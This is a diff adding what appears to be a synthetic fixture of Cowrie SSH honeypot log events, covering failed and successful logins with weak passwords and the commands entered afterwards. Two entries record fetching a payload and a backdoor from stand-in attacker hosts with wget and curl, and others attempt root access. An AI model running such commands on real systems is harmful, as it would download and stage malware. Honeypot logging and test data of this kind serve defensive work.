@@ -1,0 +1,10 @@
+{"timestamp": "2024-01-15T10:30:45.123456Z", "eventid": "cowrie.login.failed", "src_ip": "192.168.1.100", "src_port": 45678, "dst_port": 22, "session": "session1", "username": "root", "password": "123456", "protocol": "ssh"}
+{"timestamp": "2024-01-15T10:31:45.123456Z", "eventid": "cowrie.login.failed", "src_ip": "192.168.1.100", "src_port": 45679, "dst_port": 22, "session": "session2", "username": "admin", "password": "password", "protocol": "ssh"}
+{"timestamp": "2024-01-15T10:32:12.456789Z", "eventid": "cowrie.login.success", "src_ip": "192.168.1.101", "src_port": 45680, "dst_port": 22, "session": "session3", "username": "user", "password": "user123", "protocol": "ssh"}
+{"timestamp": "2024-01-15T10:32:45.789012Z", "eventid": "cowrie.command.input", "src_ip": "192.168.1.101", "session": "session3", "input": "ls -la", "command": "ls"}
+{"timestamp": "2024-01-15T10:33:15.012345Z", "eventid": "cowrie.command.input", "src_ip": "192.168.1.101", "session": "session3", "input": "uname -a", "command": "uname"}
+{"timestamp": "2024-01-15T10:33:45.345678Z", "eventid": "cowrie.command.input", "src_ip": "192.168.1.101", "session": "session3", "input": "ps aux", "command": "ps"}
+{"timestamp": "2024-01-15T10:34:15.678901Z", "eventid": "cowrie.command.input", "src_ip": "192.168.1.102", "session": "session4", "input": "wget http://malicious.com/payload.sh", "command": "wget"}
+{"timestamp": "2024-01-15T10:34:45.901234Z", "eventid": "cowrie.command.input", "src_ip": "192.168.1.102", "session": "session4", "input": "curl -o /tmp/backdoor http://evil.com/backdoor", "command": "curl"}
+{"timestamp": "2024-01-15T10:35:15.234567Z", "eventid": "cowrie.command.input", "src_ip": "192.168.1.103", "session": "session5", "input": "sudo su -", "command": "sudo"}
+{"timestamp": "2024-01-15T10:35:45.567890Z", "eventid": "cowrie.command.input", "src_ip": "192.168.1.103", "session": "session5", "input": "passwd root", "command": "passwd"}
